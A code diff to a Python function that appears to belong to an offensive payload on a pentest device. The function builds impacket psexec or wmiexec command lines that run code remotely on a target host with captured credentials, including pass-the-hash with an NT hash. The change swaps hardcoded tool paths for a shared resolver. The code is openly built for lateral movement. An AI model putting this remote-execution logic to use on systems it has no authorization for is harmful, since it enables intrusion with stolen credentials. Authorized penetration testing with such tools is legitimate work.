@@ -22,6 +22,7 @@ Controls:
   KEY3     : Exit
 """
 
+import shutil
 import os
 import sys
 import time
@@ -209,21 +210,18 @@ def _build_exec_cmd(cred, target_ip):
     domain = cred.get("domain", "WORKGROUP")
     nt_hash = cred.get("hash", "")
 
-    # Try impacket psexec first
-    if os.path.exists("/usr/local/bin/psexec.py") or os.path.exists("/usr/bin/psexec.py"):
-        psexec = "psexec.py"
-        if nt_hash:
-            return [psexec, f"{domain}/{user}@{target_ip}", "-hashes", f":{nt_hash}"]
-        return [psexec, f"{domain}/{user}:{password}@{target_ip}"]
+    # Resolve impacket psexec, then wmiexec. Debian ships most of these only
+    # under the examples dir (run via python3), so use the shared resolver which
+    # returns a command-list prefix.
+    from payloads._impacket_helper import resolve_impacket
+    for toolname in ("psexec", "wmiexec"):
+        base = resolve_impacket(toolname)
+        if base:
+            if nt_hash:
+                return base + [f"{domain}/{user}@{target_ip}", "-hashes", f":{nt_hash}"]
+            return base + [f"{domain}/{user}:{password}@{target_ip}"]
 
-    # Fallback: impacket wmiexec
-    if os.path.exists("/usr/local/bin/wmiexec.py") or os.path.exists("/usr/bin/wmiexec.py"):
-        wmiexec = "wmiexec.py"
-        if nt_hash:
-            return [wmiexec, f"{domain}/{user}@{target_ip}", "-hashes", f":{nt_hash}"]
-        return [wmiexec, f"{domain}/{user}:{password}@{target_ip}"]
-
-    # Fallback: smbclient
+    # No impacket available
     return None
 
 
